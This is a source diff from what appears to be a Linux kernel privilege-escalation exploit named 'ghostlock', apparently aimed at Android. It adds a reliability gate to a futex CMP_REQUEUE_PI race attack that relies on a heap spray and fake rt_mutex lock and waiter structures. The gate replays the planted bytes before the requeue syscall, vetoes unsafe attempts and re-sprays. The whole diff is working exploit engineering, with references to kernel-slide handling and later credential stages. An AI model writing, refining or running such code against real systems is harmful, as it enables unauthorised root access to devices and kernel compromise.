@@ -720,6 +720,158 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
     usleep(fast_repair.load()
                ? 5000
                : session::g_exploit_session.profile.race_setup_settle_us());
+    /* pass7.0 (DIAGNOSIS15): the PRE-REQUEUE walk gate. gl68/gl69 proved the
+     * pass6.9 consumer gate runs too late for the arm decision: CMP_REQUEUE_PI
+     * enters the kernel ~948 ms BEFORE the deposit lands (gl69: FUTEXOP enter
+     * t=7122739319 -> deposit_begin t=7123687089; 947-951 ms in all four
+     * trials), so a verdict computed after the deposit cannot protect the
+     * requeue, and the buffer-only view mirrors the plant image instead of the
+     * kernel page (DIAGNOSIS14 §5: no kernel-read primitive exists). This gate
+     * reads the CURRENT (pre-deposit) bytes at the armed/legacy lock+node
+     * identity from the deposit page image - the same buffer read the deposit
+     * plant-check and the consumer gate use - replays them through
+     * walkreplay::walk_gate and VETOES the arm on UNSAFE: NO CMP_REQUEUE_PI is
+     * issued, the attempt returns Retryable and the backend retry re-sprays a
+     * fresh page. Runs OUTSIDE the consumer's critical region (which stays
+     * I/O-free); this is main-thread setup before the dangerous syscall. */
+    {
+        const unsigned char *pg =
+                session::g_exploit_session.heap.skb_buffer.get();
+        const uintptr_t gate_sbase =
+                session::g_exploit_session.heap.current.base;
+        const long long gate_delta =
+                static_cast<long long>(
+                        session::g_exploit_session.heap.current.fake_w0 -
+                        gate_sbase) -
+                static_cast<long long>(kernel::W0_OFF);
+        /* The deposit stashes this attempt's slot AFTER the requeue (waiter
+         * thread, arm time), so pre-deposit the armed fields read as zero
+         * (reset per route); fall back to the legacy fixed pair exactly like
+         * the consumer gate does. */
+        const uintptr_t gate_lock_armed = armed_lock_slot.load();
+        const uintptr_t gate_node_armed = armed_lock_node.load();
+        const uintptr_t gate_lock = gate_lock_armed != 0
+                                            ? gate_lock_armed
+                                            : session::g_exploit_session.heap
+                                                      .current.fake_lock;
+        const uintptr_t gate_node = gate_node_armed != 0
+                                            ? gate_node_armed
+                                            : session::g_exploit_session.heap
+                                                      .current.fake_w0;
+        walkreplay::GateIn gin{};
+        bool gate_safe = true;
+        const char *gate_field = nullptr;
+        char gateline[192];
+        if (pg == nullptr) {
+            gate_safe = false;
+            gate_field = "chunk";
+            (void) snprintf(
+                    gateline, sizeof(gateline),
+                    "WALKGATE arm_id=%d verdict=UNSAFE field=chunk "
+                    "src=predeposit node_prio=0",
+                    arm_id.load());
+        } else {
+            const std::size_t lock_off = memory::rt_mutex_plant_buf_off(
+                    gate_lock, gate_sbase, gate_delta);
+            const std::size_t node_off = memory::rt_mutex_plant_buf_off(
+                    gate_node, gate_sbase, gate_delta);
+            if (lock_off + memory::kRtMutexHeaderBytes >
+                            attack::kPayloadChunkSize ||
+                node_off + memory::kRtMutexWaiterNodeBytes >
+                        attack::kPayloadChunkSize) {
+                gate_safe = false;
+                gate_field = "window";
+                (void) snprintf(
+                        gateline, sizeof(gateline),
+                        "WALKGATE arm_id=%d verdict=UNSAFE field=window "
+                        "src=predeposit node_prio=0",
+                        arm_id.load());
+            } else {
+                const auto rd = [&pg](std::size_t off) {
+                    std::uint64_t v = 0;
+                    std::memcpy(&v, pg + off, 8);
+                    return v;
+                };
+                const uintptr_t init_task =
+                        static_cast<uintptr_t>(profile::slide_init_task());
+                gin.task_va = gate_sbase + 0x40000;
+                gin.stack_waiter_va = gate_sbase + 0x80000;
+                gin.lock_va = gate_lock;
+                gin.node_va = gate_node;
+                gin.in0_va = gate_sbase + 0x100;
+                gin.img_base = init_task & ~static_cast<uintptr_t>(0xFFF);
+                gin.img_end = gin.img_base + 0x1000;
+                gin.lock_wait_lock = rd(lock_off + 0x00);
+                gin.lock_root = rd(lock_off + 0x08);
+                gin.lock_leftmost = rd(lock_off + 0x10);
+                gin.lock_owner = rd(lock_off + 0x18);
+                gin.node_pc = rd(node_off + 0x00);
+                gin.node_right = rd(node_off + 0x08);
+                gin.node_left = rd(node_off + 0x10);
+                gin.node_task = rd(node_off + 0x30);
+                gin.node_lock = rd(node_off + 0x38);
+                gin.node_prio = rd(node_off + 0x40);
+                /* Same stack-waiter model as the consumer gate: the trigger
+                 * blocks on the kernel-stack waiter whose wake target is
+                 * init_task (image). */
+                gin.sw_pc = gin.in0_va;
+                gin.sw_right = 0;
+                gin.sw_left = gin.in0_va + 0x10;
+                gin.sw_task = init_task;
+                gin.sw_lock = gate_lock;
+                gin.sw_prio = 140;
+                gin.task_prio = 120 + kernel::PSELECT_CONSUMER_NICE;
+                const walkreplay::Verdict gv = walkreplay::walk_gate(gin);
+                gate_safe = gv.safe;
+                gate_field = gv.safe ? nullptr : gv.field;
+                /* pass7.0: the empty-slot contract. The deposit plants the
+                 * sentinel node (prio 0xFFFFFFFF); ANY other prio word means
+                 * the slot region is HOT - recycled to a real node (the S9
+                 * class) - even when the enqueue comparison alone would sort
+                 * it right of every trigger prio (a real nice-0 node at prio
+                 * 120 beats no trigger). Fail closed on the sentinel word;
+                 * the replay above stays the walk oracle for everything
+                 * else. */
+                if (gin.node_prio != memory::kRtMutexSentinelPrio) {
+                    gate_safe = false;
+                    gate_field = "node->prio";
+                }
+                (void) snprintf(
+                        gateline, sizeof(gateline),
+                        "WALKGATE arm_id=%d verdict=%s field=%s "
+                        "src=predeposit node_prio=%016llx lock_root=%016llx "
+                        "lock_owner=%016llx",
+                        arm_id.load(), gate_safe ? "SAFE" : "UNSAFE",
+                        gate_field ? gate_field : "-",
+                        (unsigned long long) gin.node_prio,
+                        (unsigned long long) gin.lock_root,
+                        (unsigned long long) gin.lock_owner);
+            }
+        }
+        /* Eager + durable (stdout + logcat + fsynced trace fd + O_SYNC trial
+         * log): the verdict must survive even if the process dies before the
+         * next buffered line. arm_id is the monotonic per-run counter; this
+         * line precedes the arm it guards (the consumer's post-deposit
+         * WALKGATE carries arm_id+1 until another veto intervenes). */
+        pr_info("%s\n", gateline);
+        if (!gate_safe) {
+            pr_warning("TRIGGER-GUARD ABORT arm_id=%d "
+                       "reason=walk-replay-unsafe:%s src=predeposit "
+                       "requeue_skipped=1\n",
+                       arm_id.load(), gate_field ? gate_field : "?");
+            support::trial_stage("predeposit_walkgate_veto");
+            /* Retryable, NOT DirtyFailure: run_main_route_threads only
+             * fail-stops on DIRTY_FAILURE; Retryable flows into request_stop +
+             * join and the backend retry_write_stage re-arms with a fresh
+             * spray/slot/requeue. step 22 is otherwise unused (19-21 are the
+             * PI worker lifecycle failures, 58+ the credential stages). */
+            return route::RouteStatus{
+                .code = route::ROUTE_RETRYABLE,
+                .step = 22,
+                .error_number = EBUSY,
+            };
+        }
+    }
     /* pass6.2: word snapshot immediately before the armed requeue (durable
      * line before the dangerous call); the call itself is audited inside
      * futex_op (FUTEXOP enter/leave). */
